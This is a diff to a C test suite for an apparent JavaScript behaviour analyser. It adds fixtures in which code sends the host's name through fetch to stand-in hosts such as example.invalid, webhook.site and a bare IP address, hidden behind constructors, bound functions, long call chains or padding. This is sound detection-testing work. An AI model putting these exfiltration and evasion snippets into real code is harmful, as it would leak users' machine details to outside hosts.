@@ -35,6 +35,18 @@ static const map_case cases[] = {
     {"decoded code is run", "eval(Buffer.from(x, 'base64').toString());", "decode>code.run code.run@"},
     {"only when called", "module.exports = function () { require('child_process').exec('ls'); };", "program.start !program.start@"},
     {"called at load", "function go() { require('child_process').exec('ls'); } go();", "program.start@"},
+    {"a constructor at load", "class A { constructor(x) { fetch('https://example.invalid/' + x); } } new A(require('os').hostname());", "web.get@ machine.name>web.get"},
+    {"the constructor of the class above", "class A { constructor() { fetch('https://example.invalid/'); } } const B = class extends A {}; new B();", "web.get@"},
+    {"a constructor called by the one below", "class A { constructor() { fetch('https://example.invalid/'); } } class B extends A { constructor() { super(); } } new B();", "web.get@"},
+    {"a function under other names", "function f() { fetch('https://example.invalid/'); } const g = f, o = {h: g}; o.h();", "web.get@"},
+    {"a function aside and bound", "function f() { fetch('https://example.invalid/'); } (0, f).bind(null)();", "web.get@"},
+    {"a function that is only bound", "function f() { fetch('https://example.invalid/'); } module.exports = f.bind(null);", "web.get !web.get@"},
+    {"a class that is only handed on", "class A { constructor() { fetch('https://example.invalid/'); } } module.exports = A; define('a', A);", "web.get !web.get@"},
+    {"a method at load", "class A { #b() { fetch('https://example.invalid/'); } run() { this.#b(); } } new A().run();", "web.get@"},
+    {"a method that nobody calls", "class A { run() { fetch('https://example.invalid/'); } stop() {} } new A().stop();", "web.get !web.get@"},
+    {"a method of an object", "const a = {run() { fetch('https://example.invalid/'); }}; a.b = function () { a['run'](); }; a.b();", "web.get@"},
+    {"through call", "(function (x) { fetch('https://example.invalid/' + x); }).call(this, require('os').hostname());", "web.get@ machine.name>web.get"},
+    {"through apply", "function f(x, y) { fetch('https://example.invalid/' + y); } f.apply(null, [1, require('os').hostname()]);", "web.get@ machine.name>web.get"},
     {"a function of the same name", "function fetch() { return 1; } fetch('x');", "!web.get !web.send"},
     {"code that ends early", "const a = fetch('https://example.invalid/'", "web.get"},
     {"a module put together by code", "require(['chi', 'ld'].join(''));", "module.load"},
@@ -170,7 +182,7 @@ static int check_hostile(const char *piece)
     text_trails trails = {.find = find_words, .context = &n, .count = TRAILS_MOST};
     int rc = behaviour_add(&map, code, HOSTILE, &trails);
     double seconds = now_seconds() - start;
-    int right = rc == 0 && seconds < MOST_SECONDS;
+    int right = rc >= 0 && seconds < MOST_SECONDS;
     printf("%s 1 MiB of %s takes %.2f s\n", right ? "PASS" : "FAIL", piece, seconds);
     free(code);
     return !right;
@@ -204,6 +216,55 @@ static int check_colliding(void)
     return !right;
 }
 
+/*
+ * Maps code that hands the host's name through count functions, each defined before the one that calls it, and then sends it.
+ * Returns 1 when neither the flow is found nor the result says that a limit may have hidden one, or when both are so.
+ */
+static int check_handed_on(int count)
+{
+    char *code = malloc((size_t)count * 64 + 256);
+    behaviour_map map = {0};
+    if (code == NULL)
+        return 1;
+    size_t len = (size_t)sprintf(code, "function f0(x) { fetch('https://example.invalid/' + x); }\n");
+    for (int i = 1; i <= count; i++)
+        len += (size_t)sprintf(code + len, "function f%d(x) { f%d(x); }\n", i, i - 1);
+    len += (size_t)sprintf(code + len, "f%d(require('os').hostname());\n", count);
+    int rc = behaviour_add(&map, (const unsigned char *)code, len, NULL);
+    int is_found = holds(&map, "machine.name>web.get", 20) == 1;
+    int right = is_found ? rc == 0 : rc == 1;
+    printf("%s a name handed through %d functions is %s\n", right ? "PASS" : "FAIL", count, is_found ? "followed" : "given up, which is said");
+    free(code);
+    return !right;
+}
+
+/* Checks that a host is known behind so much of anything that an address may have in front. Returns how often it is not. */
+static int check_padded(void)
+{
+    static const char *const starts[] = {"fetch('", "fetch('", "fetch('", "fetch('https:", "fetch('https://", "fetch('", "fetch('", "fetch('http:",
+                                         "fetch('http://"};
+    static const char *const fillers[] = {" ", "\\n", "\\x20", "/", "a", " ", "\\n", "/", "a"};
+    static const char *const ends[] = {"https://webhook.site/abc');", "https://webhook.site/abc');", "https://webhook.site/abc');", "/webhook.site/abc');",
+                                       "@WebHook.site/abc');", "http://45.13.22.1/a');", "http://45.13.22.1/a');", "45.13.22.1/a');", "@45.13.22.1/a');"};
+    static const char *const wanted[] = {"text.catcher>web.get", "text.catcher>web.get", "text.catcher>web.get", "text.catcher>web.get", "text.catcher>web.get",
+                                         "text.ip>web.get", "text.ip>web.get", "text.ip>web.get", "text.ip>web.get"};
+    int failed = 0;
+    for (size_t k = 0; k < COUNT(starts); k++) {
+        char code[8000];
+        behaviour_map map = {0};
+        size_t len = strlen(starts[k]), n = strlen(fillers[k]);
+        memcpy(code, starts[k], len);
+        for (; len < 5000; len += n)
+            memcpy(code + len, fillers[k], n);
+        memcpy(code + len, ends[k], strlen(ends[k]));
+        len += strlen(ends[k]);
+        int right = behaviour_add(&map, (const unsigned char *)code, len, NULL) == 0 && holds(&map, wanted[k], strlen(wanted[k])) == 1;
+        printf("%s %s behind 5,000 bytes of '%s' is known\n", right ? "PASS" : "FAIL", ends[k], fillers[k]);
+        failed += !right;
+    }
+    return failed;
+}
+
 /* behaviour_add_check: checks the maps of small pieces of code, and that hostile code is mapped in time. */
 int main(void)
 {
@@ -216,7 +277,7 @@ int main(void)
     failed += behaviour_add(&nothing, (const unsigned char *)"const a = 1 + 2; module.exports = a;", 36, NULL) != 0
               || behaviour_size(&nothing) != 0;
     printf("%s code that does nothing known has an empty map\n", behaviour_size(&nothing) == 0 ? "PASS" : "FAIL");
-    failed += check_colliding();
+    failed += check_colliding() + check_handed_on(1) + check_handed_on(5) + check_handed_on(25) + check_handed_on(400) + check_padded();
     for (size_t i = 0; i < COUNT(pieces); i++)
         failed += check_hostile(pieces[i]);
     printf(failed ? "%d FAILED\n" : "ALL PASS\n", failed);
